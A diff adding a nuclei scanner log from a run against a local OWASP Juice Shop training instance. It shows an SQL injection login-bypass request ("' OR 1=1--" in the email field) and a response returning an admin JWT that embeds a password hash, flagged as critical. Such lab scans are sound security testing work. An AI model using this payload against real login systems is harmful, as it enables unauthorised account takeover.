@@ -1,0 +1,48 @@
+
+                     __     _
+   ____  __  _______/ /__  (_)
+  / __ \/ / / / ___/ / _ \/ /
+ / / / / /_/ / /__/ /  __/ /
+/_/ /_/\__,_/\___/_/\___/_/   v3.11.1
+
+		projectdiscovery.io
+
+[[34mINF[0m] Current nuclei version: v3.11.1 ([92mlatest[0m)
+[[34mINF[0m] Current nuclei-templates version: v10.5.4 ([92mlatest[0m)
+[[33mWRN[0m] Scan results upload to cloud is disabled.
+[[34mINF[0m] New templates added in latest release: 149
+[[34mINF[0m] Templates loaded for current scan: 1
+[[33mWRN[0m] Loading 1 unsigned templates for scan. Use with caution.
+[[34mINF[0m] Targets loaded for current scan: 1
+[[34mINF[0m] [juiceshop-sqli-login-bypass-danbe] Dumped HTTP request for http://127.0.0.1:3000/rest/user/login
+
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0
+Content-Length: 37
+Content-Type: application/json
+Accept-Encoding: gzip
+
+{"email":"' OR 1=1--","password":"x"}
+[[35mDBG[0m] [juiceshop-sqli-login-bypass-danbe] Dumped HTTP response http://127.0.0.1:3000/rest/user/login
+
+[32mH[0m[32mT[0m[32mT[0m[32mP[0m[32m/[0m[32m1[0m[32m.[0m[32m1[0m[32m [0m[32m2[0m[32m0[0m[32m0[0m OK
+Content-Length: 799
+Access-Control-Allow-Origin: *
+Connection: keep-alive
+Content-Type: application/json; charset=utf-8
+Date: [retiree]
+Etag: W/"31f-NCoikqx4N3ZFKn/ApyTURRomvMA"
+Feature-Policy: payment 'self'
+Keep-Alive: timeout=5
+Vary: Accept-Encoding
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+X-Recruiting: /#/jobs
+
+{"authentication":{"[32mt[0m[32mo[0m[32mk[0m[32me[0m[32mn[0m":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJzdGF0dXMiOiJzdWNjZXNzIiwiZGF0YSI6eyJpZCI6MSwidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImFkbWluQGp1aWNlLXNoLm9wIiwicGFzc3dvcmQiOiIwMTkyMDIzYTdiYmQ3MzI1MDUxNmYwNjlkZjE4YjUwMCIsInJvbGUiOiJhZG1pbiIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIiLCJwcm9maWxlSW1hZ2UiOiJhc3NldHMvcHVibGljL2ltYWdlcy91cGxvYWRzL2RlZmF1bHRBZG1pbi5wbmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjQgMTY6MTE6MDQuMDU3ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjQgMTY6MTE6MDQuMDU3ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImlhdCI6MTc5ODEzNTM0Nn0.FIGCKqC42P570-f-Z7wRzSKykSHLleAcj8rgbDqdNcIAJ8ncUPoVxtAka4OXzDShQRv6jSUHZqByCIygu_Shh6XZW5NJwblDDFsK7HbNmLeoWh64M-2HaMJpJAUvCZ3DhB26IAFiS_KfWBXac1W8dGnfeLlEFTqQ5e73K2D4qUc","bid":1,"umail":"[32ma[0m[32md[0m[32mm[0m[32mi[0m[32mn[0m[32m@[0m[32mj[0m[32mu[0m[32mi[0m[32mc[0m[32me[0m[32m-[0m[32ms[0m[32mh[0m[32m.[0m[32mo[0m[32mp[0m"}}
+[[92mjuiceshop-sqli-login-bypass-danbe[0m:[1;92mword-1[0m] [[94mhttp[0m] [[31mcritical[0m] http://127.0.0.1:3000/rest/user/login
+[[92mjuiceshop-sqli-login-bypass-danbe[0m:[1;92mword-2[0m] [[94mhttp[0m] [[31mcritical[0m] http://127.0.0.1:3000/rest/user/login
+[[92mjuiceshop-sqli-login-bypass-danbe[0m:[1;92mstatus-3[0m] [[94mhttp[0m] [[31mcritical[0m] http://127.0.0.1:3000/rest/user/login
+[[34mINF[0m] Scan completed in 27.1825ms. 3 matches found.
+[[34mINF[0m] HTTP connections: 1 total, 1 new, 0 reused (0.0%)
